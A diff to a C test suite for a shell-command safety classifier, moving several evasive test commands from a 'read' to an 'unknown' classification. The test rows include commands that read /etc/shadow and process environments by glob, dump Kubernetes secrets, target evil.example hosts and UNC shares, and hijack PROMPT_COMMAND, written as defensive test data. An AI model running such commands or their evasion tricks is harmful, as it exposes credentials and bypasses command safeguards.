@@ -61,12 +61,12 @@ static const R3Row r3_rows[] = {
     { "systemctl status {-H,evil.example}", CMD_READ, 0 },
     { "kubectl get pods {--server=evil.example,-A}", CMD_READ, 0 },
     { "helm list {--kube-apiserver,evil:6443}", CMD_READ, 0 },
-    { "kubectl get {secrets,pods} -o yaml", CMD_READ, 1 },
-    { "ls {//evil/share,x}", CMD_READ, 1 },
+    { "kubectl get {secrets,pods} -o yaml", CMD_UNKNOWN, 1 },
+    { "ls {//evil/share,x}", CMD_UNKNOWN, 1 },
     /* 4: -f is not a value-taking letter */
     { "kubectl logs -fs evil.example:6443 pod", CMD_READ, 0 },
     /* 5: an escape between the backslashes */
-    { "ls \\`\\evil\\share", CMD_READ, 1 },
+    { "ls \\`\\evil\\share", CMD_UNKNOWN, 1 },
     /* 6, 8: assignments */
     { "printf -v PROMPT_COMMAND 'touch /tmp/p'", CMD_WRITE, 0 },
     { "echo ${PROMPT_COMMAND:=touch /tmp/p}", CMD_WRITE, 0 },
@@ -86,9 +86,9 @@ static const R3Row r3_rows[] = {
     /* minor */
     { "redis-cli CONFIG GET maxmemory requirepass", CMD_WRITE, 1 },
     { "redis-cli CONFIG GET maxmemory masterauth", CMD_WRITE, 1 },
-    { "cat /etc/shad*", CMD_READ, 1 },
-    { "cat .en?", CMD_READ, 1 },
-    { "cat /proc/self/enviro?", CMD_READ, 1 },
+    { "cat /etc/shad*", CMD_UNKNOWN, 1 },
+    { "cat .en?", CMD_UNKNOWN, 1 },
+    { "cat /proc/self/enviro?", CMD_UNKNOWN, 1 },
     /* false positives: no UNC marker */
     { "find . -printf '%p\\\\n'", CMD_READ, 0 },
     { "find . -regex '.*\\\\.c'", CMD_READ, 0 },
@@ -147,7 +147,7 @@ int test_r3_caret_on_the_unknown_ruleset(void) {
     };
     int bad = 0;
     for (int i = 0; words[i]; i++)
-        if (!r3_check(words[i], CMD_PLATFORM_UNKNOWN, CMD_READ, 1)) bad++;
+        if (!r3_check(words[i], CMD_PLATFORM_UNKNOWN, CMD_UNKNOWN, 1)) bad++;
     if (!r3_check("kubectl get pods --ser^ver=evil.example", CMD_PLATFORM_UNKNOWN, CMD_READ, 0)) bad++;
     ASSERT_EQ(bad, 0);
     TEST_END();
@@ -174,17 +174,17 @@ int test_r3_a_cut_argument_marks(void) {
         o = (size_t)snprintf(buf, 4096, "kubectl get pods -");
         for (int i = 0; i < 170; i++) buf[o++] = 'A';
         snprintf(buf + o, 4096 - o, "s evil");
-        if (!r3_check(buf, plats[k], CMD_READ, 1)) bad++;
+        if (!r3_check(buf, plats[k], CMD_UNKNOWN, 1)) bad++;
 
         o = (size_t)snprintf(buf, 4096, "kubectl get ");
         for (int i = 0; i < 33; i++) o = r3_appendf(buf, 4096, o, "pods,");
         snprintf(buf + o, 4096 - o, "secrets -o yaml");
-        if (!r3_check(buf, plats[k], CMD_READ, 1)) bad++;
+        if (!r3_check(buf, plats[k], CMD_UNKNOWN, 1)) bad++;
 
         o = (size_t)snprintf(buf, 4096, "grep -E '(");
         for (int i = 0; i < 170; i++) buf[o++] = 'z';
         snprintf(buf + o, 4096 - o, ")|password' f");
-        if (!r3_check(buf, plats[k], CMD_READ, 1)) bad++;
+        if (!r3_check(buf, plats[k], CMD_UNKNOWN, 1)) bad++;
     }
     free(buf);
     ASSERT_EQ(bad, 0);
